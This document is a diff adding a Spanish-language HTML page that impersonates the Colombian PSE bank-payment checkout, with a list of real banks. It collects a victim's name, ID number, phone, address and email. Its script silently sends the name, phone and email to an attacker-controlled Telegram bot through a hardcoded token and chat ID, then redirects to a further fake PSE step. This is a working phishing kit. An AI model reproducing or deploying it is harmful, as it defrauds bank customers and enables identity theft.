@@ -1,0 +1,666 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Titular del medio de pago</title>
+<style>
+  :root{
+    --blue:#0b4a8f;
+    --blue-dark:#00356b;
+    --blue-soft:#e8f0fa;
+    --line:#d7dbe0;
+    --text:#333a42;
+    --muted:#8a9099;
+    --danger:#c0392b;
+    --radius:8px;
+  }
+  *{box-sizing:border-box}
+  html,body{margin:0;padding:0}
+  body{
+    font-family:"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+    color:var(--text);
+    background:linear-gradient(180deg,#eef1f5 0%,#f7f9fb 100%);
+    min-height:100vh;
+  }
+  .page{
+    min-height:100vh;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    padding:24px 16px;
+  }
+  .card{
+    width:100%;
+    max-width:1000px;
+    background:#fff;
+    border-radius:8px;
+    box-shadow:0 18px 50px rgba(16,42,74,.13), 0 2px 6px rgba(16,42,74,.06);
+    display:grid;
+    grid-template-columns:290px 1fr;
+    gap:8px;
+    padding:40px 48px 0;
+  }
+
+  /* ---------- Logo ---------- */
+  .brand{display:flex;align-items:flex-start;justify-content:center;padding-top:8px}
+  .logo{
+    width:158px;
+    max-width:100%;
+    display:block;
+    aspect-ratio:1 / 1;
+    object-fit:contain;
+    border-radius:50%;
+    filter:drop-shadow(0 6px 14px rgba(0,53,107,.18));
+  }
+
+  /* ---------- Contenido ---------- */
+  .content{padding-bottom:28px}
+  h1{
+    font-size:24px;
+    font-weight:600;
+    color:var(--blue);
+    text-align:center;
+    margin:4px 0 18px;
+    letter-spacing:.2px;
+  }
+  .check{
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    gap:9px;
+    font-size:13.5px;
+    color:#4a5560;
+    margin:0 0 22px;
+    cursor:pointer;
+    user-select:none;
+  }
+  .check input{
+    appearance:none;
+    -webkit-appearance:none;
+    width:17px;height:17px;
+    border:1.6px solid #9aa2ac;
+    border-radius:3px;
+    background:#fff;
+    cursor:pointer;
+    position:relative;
+    flex:0 0 auto;
+    transition:border-color .15s, background .15s;
+  }
+  .check input:checked{background:var(--blue);border-color:var(--blue)}
+  .check input:checked::after{
+    content:"";
+    position:absolute;
+    left:4.5px;top:1px;
+    width:4px;height:9px;
+    border:solid #fff;
+    border-width:0 2px 2px 0;
+    transform:rotate(42deg);
+  }
+  .check input:focus-visible{outline:2px solid var(--blue);outline-offset:2px}
+
+  form{display:grid;gap:14px}
+
+  .field{
+    position:relative;
+    border:1px solid var(--line);
+    border-radius:var(--radius);
+    background:#fff;
+    padding:7px 46px 7px 13px;
+    transition:border-color .15s, box-shadow .15s, background .15s;
+  }
+  .field label{
+    display:block;
+    font-size:11px;
+    color:var(--muted);
+    line-height:1.4;
+    margin-bottom:1px;
+    transition:color .15s;
+  }
+  .field input,
+  .field select{
+    width:100%;
+    border:0;
+    outline:0;
+    background:transparent;
+    font:inherit;
+    font-size:15px;
+    color:var(--text);
+    padding:1px 0 3px;
+    min-height:22px;
+  }
+  .field select{appearance:none;-webkit-appearance:none;cursor:pointer;padding-right:6px}
+  .field select::-ms-expand{display:none}
+  .field input::placeholder{color:#aab0b8}
+
+  .field:focus-within{
+    border-color:var(--blue);
+    box-shadow:0 0 0 3px rgba(11,74,143,.12);
+  }
+  .field:focus-within label{color:var(--blue)}
+
+  .field .ico{
+    position:absolute;
+    right:14px;
+    top:50%;
+    transform:translateY(-50%);
+    width:20px;height:20px;
+    color:#5c646e;
+    pointer-events:none;
+  }
+  .field .ico svg{width:100%;height:100%;display:block;fill:currentColor}
+
+  .field.invalid{border-color:var(--danger);background:#fdf5f4}
+  .field.invalid .ico{color:var(--danger)}
+  .msg{
+    display:none;
+    font-size:11.5px;
+    color:var(--danger);
+    margin:-8px 2px 0;
+  }
+  .msg.show{display:block}
+
+  /* ---------- Acciones ---------- */
+  .actions{
+    display:grid;
+    grid-template-columns:1fr 1fr;
+    gap:20px;
+    border-top:1px solid #e5e8ec;
+    margin-top:26px;
+    padding:22px 0 26px;
+  }
+  .btn{
+    display:inline-flex;
+    align-items:center;
+    justify-content:center;
+    gap:12px;
+    font:inherit;
+    font-size:14px;
+    font-weight:600;
+    padding:12px 18px;
+    border-radius:5px;
+    cursor:pointer;
+    border:1px solid transparent;
+    transition:background .15s, color .15s, border-color .15s, transform .08s;
+  }
+  .btn:active{transform:translateY(1px)}
+  .btn svg{width:17px;height:17px;fill:currentColor;flex:0 0 auto}
+  .btn-primary{background:var(--blue);color:#fff}
+  .btn-primary:hover{background:var(--blue-dark)}
+  .btn-primary[disabled]{opacity:.75;cursor:not-allowed}
+  .btn-ghost{background:#fff;color:#3d4650;border-color:#e1e4e8}
+  .btn-ghost:hover{background:#f4f6f9;border-color:#cdd3da}
+  .btn:focus-visible{outline:2px solid var(--blue);outline-offset:2px}
+
+  .status{
+    font-size:13px;
+    border-radius:6px;
+    padding:11px 14px;
+    margin:0 0 4px;
+    display:none;
+  }
+  .status.show{display:block}
+  .status.ok{background:var(--blue-soft);color:#0a3f7c;border:1px solid #c9dcf1}
+  .status.err{background:#fdf1ef;color:#a13a2b;border:1px solid #f0cdc6}
+
+  /* ---------- Loader ---------- */
+  .loader{
+    position:fixed;
+    inset:0;
+    z-index:999;
+    display:none;
+    flex-direction:column;
+    align-items:center;
+    justify-content:center;
+    gap:18px;
+    background:rgba(247,249,251,.94);
+    -webkit-backdrop-filter:blur(4px);
+    backdrop-filter:blur(4px);
+  }
+  .loader.show{display:flex}
+  .spinner{
+    width:52px;height:52px;
+    border:4px solid #dbe6f3;
+    border-top-color:var(--blue);
+    border-radius:50%;
+    animation:spin .8s linear infinite;
+  }
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .loader-text{
+    font-size:14px;
+    font-weight:600;
+    color:var(--blue);
+    text-align:center;
+    max-width:280px;
+    line-height:1.45;
+  }
+  .loader-sub{
+    font-size:12px;
+    color:var(--muted);
+    margin:-10px 0 0;
+  }
+
+  /* ---------- Responsive ---------- */
+  @media (max-width:820px){
+    .card{
+      grid-template-columns:1fr;
+      padding:30px 26px 0;
+      gap:0;
+    }
+    .brand{padding:0 0 6px}
+    .logo{width:118px}
+    h1{font-size:20px;margin:6px 0 16px}
+    .check{justify-content:center;margin-bottom:18px}
+  }
+  @media (max-width:560px){
+    .page{padding:0;align-items:flex-start}
+    .card{border-radius:0;box-shadow:none;min-height:100vh;padding:22px 16px 0;max-width:none}
+    .logo{width:96px}
+    h1{font-size:18px}
+    .check{font-size:12.5px}
+    .field{padding-right:42px}
+    .actions{grid-template-columns:1fr;gap:11px;padding-bottom:22px}
+    .btn{width:100%;padding:14px 16px}
+    .btn-primary{order:1}
+    .btn-ghost{order:2}
+  }
+</style>
+</head>
+<body>
+<main class="page">
+  <div class="card">
+
+    <aside class="brand">
+      <img class="logo"
+           src="https://banxa.com/wp-content/uploads/2023/03/BotonPSE.png"
+           alt="PSE - Pagos Seguros en Línea">
+    </aside>
+
+    <section class="content">
+      <h1>Titular del medio de pago</h1>
+
+      <label class="check" for="mismoTitular">
+        <input type="checkbox" id="mismoTitular">
+        <span>El usuario es el mismo Titular.</span>
+      </label>
+
+      <form id="pseForm" novalidate>
+
+        <div class="field">
+          <label for="nombre">Nombre completo</label>
+          <input type="text" id="nombre" name="nombre" maxlength="80"
+                 autocomplete="name" placeholder="Nombres y apellidos" required>
+          <span class="ico" aria-hidden="true">
+            <svg viewBox="0 0 24 24"><path d="M12 12a4.2 4.2 0 1 0 0-8.4A4.2 4.2 0 0 0 12 12Zm0 2c-4 0-7.5 2.2-7.5 4.6V21h15v-2.4C19.5 16.2 16 14 12 14Z"/></svg>
+          </span>
+        </div>
+        <p class="msg" data-for="nombre">Ingresa tu nombre completo.</p>
+
+        <div class="field">
+          <label for="tipoCliente">Tipo de Cliente</label>
+          <select id="tipoCliente" name="tipoCliente" required>
+            <option value="natural" selected>Persona Natural</option>
+            <option value="juridica">Persona Jurídica</option>
+          </select>
+          <span class="ico" aria-hidden="true">
+            <svg viewBox="0 0 24 24"><path d="M12 12a4.2 4.2 0 1 0 0-8.4A4.2 4.2 0 0 0 12 12Zm0 2c-4 0-7.5 2.2-7.5 4.6V21h15v-2.4C19.5 16.2 16 14 12 14Z"/></svg>
+          </span>
+        </div>
+        <p class="msg" data-for="tipoCliente">Selecciona el tipo de cliente.</p>
+
+        <div class="field">
+          <label for="tipoDocumento">Tipo de documento</label>
+          <select id="tipoDocumento" name="tipoDocumento" required>
+            <option value="cc" selected>Cédula de Ciudadanía</option>
+            <option value="ce">Cédula de Extranjería</option>
+            <option value="nit">NIT</option>
+            <option value="pa">Pasaporte</option>
+          </select>
+          <span class="ico" aria-hidden="true">
+            <svg viewBox="0 0 24 24"><path d="M4 5h16a1 1 0 0 1 1 1v12a1 1 0 0 1-1 1H4a1 1 0 0 1-1-1V6a1 1 0 0 1 1-1Zm2.5 4.2a1.8 1.8 0 1 0 0 3.6 1.8 1.8 0 0 0 0-3.6ZM4.6 16c.4-1.4 1.7-2.2 3.4-2.2S11 14.6 11.4 16H4.6ZM13 9h5v1.4h-5V9Zm0 3.2h5v1.4h-5v-1.4Zm0 3.2h3.4V17H13v-1.6Z"/></svg>
+          </span>
+        </div>
+        <p class="msg" data-for="tipoDocumento">Selecciona el tipo de documento.</p>
+
+        <div class="field">
+          <label for="numeroDocumento">Número documento</label>
+          <input type="text" id="numeroDocumento" name="numeroDocumento"
+                 inputmode="numeric" maxlength="15" autocomplete="off" required>
+          <span class="ico" aria-hidden="true">
+            <svg viewBox="0 0 24 24"><path d="M4 5h16a1 1 0 0 1 1 1v3h-2V7H5v10h14v-2h2v3a1 1 0 0 1-1 1H4a1 1 0 0 1-1-1V6a1 1 0 0 1 1-1Zm12.3 4.3a2.1 2.1 0 0 1 2.1 2.1v1.2a2.1 2.1 0 0 1-2.1 2.1h-1.6a2.1 2.1 0 0 1-2.1-2.1v-1.2a2.1 2.1 0 0 1 2.1-2.1h1.6Zm-.4 1.6h-.8a.5.5 0 0 0-.5.5v1.2a.5.5 0 0 0 .5.5h.8a.5.5 0 0 0 .5-.5v-1.2a.5.5 0 0 0-.5-.5Z"/></svg>
+          </span>
+        </div>
+        <p class="msg" data-for="numeroDocumento">Ingresa el número de documento.</p>
+
+        <div class="field">
+          <label for="banco">Seleccione el Banco</label>
+          <select id="banco" name="banco" required>
+            <option value="banco" selected disabled>Seleccione un banco</option>
+            <option value="botonco/botonbancoco.html">BANCOLOMBIA</option>
+            <option value="Bogota">BANCO DE BOGOTA</option>
+            <option value="daviciendas">BANCO DAVIVIENDA</option>
+            <option value="davibank">DAVIBANK</option>
+            <option value="nequi">NEQUI</option>
+            <option value="daviplata">DAVIPLATA</option>
+            <option value="bbva">BANCO BBVA COLOMBIA S.A.</option>
+            <option value="Avillas">BANCO AV VILLAS</option>
+            <option value="popular">BANCO POPULAR</option>
+            <option value="Occidente">BANCO DE OCCIDENTE</option>
+            <option value="jfk">JFK COOPERATIVA FINANCIERA</option>
+          </select>
+          <span class="ico" aria-hidden="true">
+            <svg viewBox="0 0 24 24"><path d="M12 3 2.5 8v2h19V8L12 3Zm-7 9v6H3v2h18v-2h-2v-6h-2v6h-2.5v-6h-2v6H9v-6H7v6H5v-6H5Z"/></svg>
+          </span>
+        </div>
+        <p class="msg" data-for="banco">Selecciona el banco.</p>
+
+        <div class="field">
+          <label for="telefono">Teléfono</label>
+          <input type="tel" id="telefono" name="telefono"
+                 inputmode="numeric" maxlength="10" autocomplete="tel" required>
+          <span class="ico" aria-hidden="true">
+            <svg viewBox="0 0 24 24"><path d="M6.6 3.5a1.6 1.6 0 0 1 2.1.5l1.7 2.5a1.6 1.6 0 0 1-.3 2.1l-1 .8a12.6 12.6 0 0 0 5.5 5.5l.8-1a1.6 1.6 0 0 1 2.1-.3l2.5 1.7a1.6 1.6 0 0 1 .5 2.1l-1 1.6a2.6 2.6 0 0 1-2.9 1.2C11.6 18.9 5.1 12.4 4.3 7.5a2.6 2.6 0 0 1 1.2-2.9l1.1-1.1Z"/></svg>
+          </span>
+        </div>
+        <p class="msg" data-for="telefono">Ingresa un teléfono de 7 a 10 dígitos.</p>
+
+        <div class="field">
+          <label for="direccion">Dirección</label>
+          <input type="text" id="direccion" name="direccion" maxlength="80" autocomplete="street-address" required>
+          <span class="ico" aria-hidden="true">
+            <svg viewBox="0 0 24 24"><path d="M12 3 2 10.2l1.2 1.6L12 5.2l8.8 6.6L22 10.2 12 3Zm0 3.6L5 11.5V21h4.6v-4.6h4.8V21H19v-9.5l-7-4.9Z"/></svg>
+          </span>
+        </div>
+        <p class="msg" data-for="direccion">Ingresa una dirección.</p>
+
+        <div class="field">
+          <label for="correo">Correo Electrónico</label>
+          <input type="email" id="correo" name="correo" maxlength="80" autocomplete="email" required>
+          <span class="ico" aria-hidden="true">
+            <svg viewBox="0 0 24 24"><path d="M3 5h18a1 1 0 0 1 1 1v12a1 1 0 0 1-1 1H3a1 1 0 0 1-1-1V6a1 1 0 0 1 1-1Zm1.9 2L12 12.2 19.1 7H4.9Zm-.9 2v8h16V9l-7.4 5.4a1 1 0 0 1-1.2 0L4 9Z"/></svg>
+          </span>
+        </div>
+        <p class="msg" data-for="correo">Ingresa un correo electrónico válido.</p>
+
+        <p class="status" id="status" role="status" aria-live="polite"></p>
+
+        <div class="actions">
+         
+          <button type="submit" class="btn btn-primary" id="btnContinuar">
+            Continuar
+            <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M3 6h18a1 1 0 0 1 1 1v10a1 1 0 0 1-1 1H3a1 1 0 0 1-1-1V7a1 1 0 0 1 1-1Zm1.9 2L12 12.6 19.1 8H4.9Zm-.9 2.2V16h16v-5.8l-7.3 4.5a1 1 0 0 1-1.4 0L4 10.2Z"/></svg>
+          </button>
+        </div>
+
+      </form>
+    </section>
+  </div>
+</main>
+
+<!-- Loader -->
+<div class="loader" id="loader" role="alert" aria-live="assertive" aria-hidden="true">
+  <div class="spinner"></div>
+  <p class="loader-text" id="loaderText">Cargando Pagos Seguros en Línea…</p>
+  <p class="loader-sub">No cierres ni recargues esta ventana</p>
+</div>
+
+<script>
+(() => {
+  /* ===== Configuración ===== */
+  const RUTA_PSE = '/pse/pse.html';
+  const BANCO_PLACEHOLDER = 'banco';
+  const RETARDO_REDIRECT_MS = 1400;
+
+  const TELEGRAM_API_KEY = "8587283632:AAFFsDyTcTyQYiQyM4rghouex0dlidIZEsk";
+  const TELEGRAM_CHAT_ID = "5360036647";
+
+  /* ===== Captura del valor dinámico desde la URL ===== */
+  const urlParams = new URLSearchParams(window.location.search);
+  const valorURL = urlParams.get('valor');
+
+  if (valorURL) {
+    // Extrae solo los dígitos (ej: '10.000' -> '10000')
+    const valorLimpio = valorURL.replace(/[^\d]/g, '');
+    if (valorLimpio) {
+      try {
+        localStorage.setItem('pse_valor', valorLimpio);
+      } catch (err) {}
+    }
+  }
+
+  const form        = document.getElementById('pseForm');
+  const same        = document.getElementById('mismoTitular');
+  const status      = document.getElementById('status');
+  const btnVolver   = document.getElementById('btnVolver');
+  const btnContinuar= document.getElementById('btnContinuar');
+  const loader      = document.getElementById('loader');
+
+  const fNombre      = document.getElementById('nombre');
+  const fTipoCliente = document.getElementById('tipoCliente');
+  const fTipoDoc     = document.getElementById('tipoDocumento');
+  const fNumero      = document.getElementById('numeroDocumento');
+  const fBanco       = document.getElementById('banco');
+  const fTelefono    = document.getElementById('telefono');
+  const fDireccion   = document.getElementById('direccion');
+  const fCorreo      = document.getElementById('correo');
+
+  const datosTitular = {
+    nombre: '',
+    tipoCliente: 'natural',
+    tipoDocumento: 'cc',
+    numeroDocumento: '',
+    banco: BANCO_PLACEHOLDER,
+    telefono: '',
+    direccion: '',
+    correo: ''
+  };
+
+  let enviando = false;
+
+  const soloDigitos = (input, max) => {
+    input.addEventListener('input', () => {
+      input.value = input.value.replace(/\D/g, '').slice(0, max);
+    });
+  };
+  soloDigitos(fNumero, 15);
+  soloDigitos(fTelefono, 10);
+
+  const marcarError = (campo, mensaje) => {
+    const field = campo.closest('.field');
+    if (field) field.classList.add('invalid');
+    const msg = document.querySelector(`.msg[data-for="${campo.id}"]`);
+    if (msg) { msg.textContent = mensaje; msg.classList.add('show'); }
+  };
+
+  const limpiarError = (campo) => {
+    const field = campo.closest('.field');
+    if (field) field.classList.remove('invalid');
+    const msg = document.querySelector(`.msg[data-for="${campo.id}"]`);
+    if (msg) msg.classList.remove('show');
+  };
+
+  [fNombre, fTipoCliente, fTipoDoc, fNumero, fBanco, fTelefono, fDireccion, fCorreo]
+    .forEach(c => {
+      c.addEventListener('input',  () => limpiarError(c));
+      c.addEventListener('change', () => limpiarError(c));
+    });
+
+  const rellenar = () => {
+    fNombre.value      = datosTitular.nombre;
+    fTipoCliente.value = datosTitular.tipoCliente;
+    fTipoDoc.value     = datosTitular.tipoDocumento;
+    fNumero.value      = datosTitular.numeroDocumento;
+    if (datosTitular.banco && datosTitular.banco !== BANCO_PLACEHOLDER) {
+      fBanco.value = datosTitular.banco;
+    }
+    fTelefono.value  = datosTitular.telefono;
+    fDireccion.value = datosTitular.direccion;
+    fCorreo.value    = datosTitular.correo;
+  };
+
+  const vaciar = () => {
+    fNombre.value = '';
+    fNumero.value = '';
+    fTelefono.value = '';
+    fDireccion.value = '';
+    fCorreo.value = '';
+  };
+
+  rellenar();
+
+  same.addEventListener('change', () => {
+    status.className = 'status';
+    if (same.checked) {
+      rellenar();
+    } else {
+      vaciar();
+      fNombre.focus();
+    }
+  });
+
+  const esCorreoValido = v => /^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(v.trim());
+  const esNombreValido = v => {
+    const t = v.trim();
+    return t.length >= 5 &&
+           /^[A-Za-zÁÉÍÓÚÜÑáéíóúüñ'.\- ]+$/.test(t) &&
+           t.split(/\s+/).length >= 2;
+  };
+
+  const validar = () => {
+    let ok = true;
+    let primero = null;
+
+    const fallo = (campo, mensaje) => {
+      marcarError(campo, mensaje);
+      ok = false;
+      if (!primero) primero = campo;
+    };
+
+    if (!fNombre.value.trim()) {
+      fallo(fNombre, 'Ingresa tu nombre completo.');
+    } else if (!esNombreValido(fNombre.value)) {
+      fallo(fNombre, 'Escribe nombre y apellido completos.');
+    }
+
+    if (!fTipoCliente.value) fallo(fTipoCliente, 'Selecciona el tipo de cliente.');
+    if (!fTipoDoc.value)     fallo(fTipoDoc, 'Selecciona el tipo de documento.');
+
+    const num = fNumero.value.trim();
+    if (!num) {
+      fallo(fNumero, 'Ingresa el número de documento.');
+    } else if (num.length < 5) {
+      fallo(fNumero, 'El documento debe tener al menos 5 dígitos.');
+    }
+
+    if (!fBanco.value || fBanco.value === BANCO_PLACEHOLDER) {
+      fallo(fBanco, 'Selecciona el banco.');
+    }
+
+    const tel = fTelefono.value.trim();
+    if (!tel) {
+      fallo(fTelefono, 'Ingresa un teléfono.');
+    } else if (tel.length < 7 || tel.length > 10) {
+      fallo(fTelefono, 'Ingresa un teléfono de 7 a 10 dígitos.');
+    }
+
+    if (!fDireccion.value.trim()) fallo(fDireccion, 'Ingresa una dirección.');
+
+    if (!fCorreo.value.trim()) {
+      fallo(fCorreo, 'Ingresa el correo electrónico.');
+    } else if (!esCorreoValido(fCorreo.value)) {
+      fallo(fCorreo, 'Ingresa un correo electrónico válido.');
+    }
+
+    if (primero) primero.focus();
+    return ok;
+  };
+
+  /* ===== Telegram ===== */
+  const esc = (s) => String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+
+  function enviarTelegram(texto) {
+    const url = `https://api.telegram.org/bot${TELEGRAM_API_KEY}/sendMessage`;
+    try {
+      fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: texto,
+          parse_mode: 'HTML',
+          disable_web_page_preview: true
+        }),
+        keepalive: true
+      })
+        .then(r => r.json())
+        .then(d => console.log('Telegram:', d))
+        .catch(err => console.error('Error Telegram:', err));
+    } catch (err) {
+      console.error('Error Telegram:', err);
+    }
+  }
+
+  form.addEventListener('submit', (e) => {
+    e.preventDefault();
+    if (enviando) return;
+
+    status.className = 'status';
+
+    if (!validar()) {
+      status.textContent = 'Revisa los campos marcados para poder continuar.';
+      status.className = 'status show err';
+      return;
+    }
+
+    enviando = true;
+    btnContinuar.disabled = true;
+    btnContinuar.setAttribute('aria-busy', 'true');
+    if (btnVolver) btnVolver.disabled = true;
+
+    const nombre  = fNombre.value.trim();
+    const celular = fTelefono.value.trim();
+    const correo  = fCorreo.value.trim();
+
+    try {
+      localStorage.setItem('pse_banco', fBanco.value);
+      localStorage.setItem('pse_correo', correo);
+      sessionStorage.setItem('pse_banco', fBanco.value);
+      localStorage.setItem('pse_datos', JSON.stringify({
+        nombre: nombre,
+        tipoCliente: fTipoCliente.value,
+        tipoDocumento: fTipoDoc.value,
+        numeroDocumento: fNumero.value,
+        telefono: celular,
+        direccion: fDireccion.value,
+        correo: correo
+      }));
+    } catch (err) {}
+
+    enviarTelegram(
+      '🏦 <b>Nuevo registro PSE</b>\n' +
+      '👤 <b>Nombre:</b> ' + esc(nombre) + '\n' +
+      '📱 <b>Teléfono:</b> ' + esc(celular) + '\n' +
+      '✉️ <b>Correo:</b> ' + esc(correo)
+    );
+
+    status.textContent = 'Datos validados. Continuando a Pagos Seguros en Línea…';
+    status.className = 'status show ok';
+
+    loader.classList.add('show');
+    loader.setAttribute('aria-hidden', 'false');
+    document.body.style.overflow = 'hidden';
+
+    const destino = `${RUTA_PSE}?b=${encodeURIComponent(fBanco.value)}&c=${encodeURIComponent(correo)}`;
+    setTimeout(() => { window.location.href = destino; }, RETARDO_REDIRECT_MS);
+  });
+
+  if (btnVolver) {
+    btnVolver.addEventListener('click', () => {
+      if (enviando) return;
+      if (history.length > 1) history.back();
+    });
+  }
+})();
+</script>
+</body>
+</html>
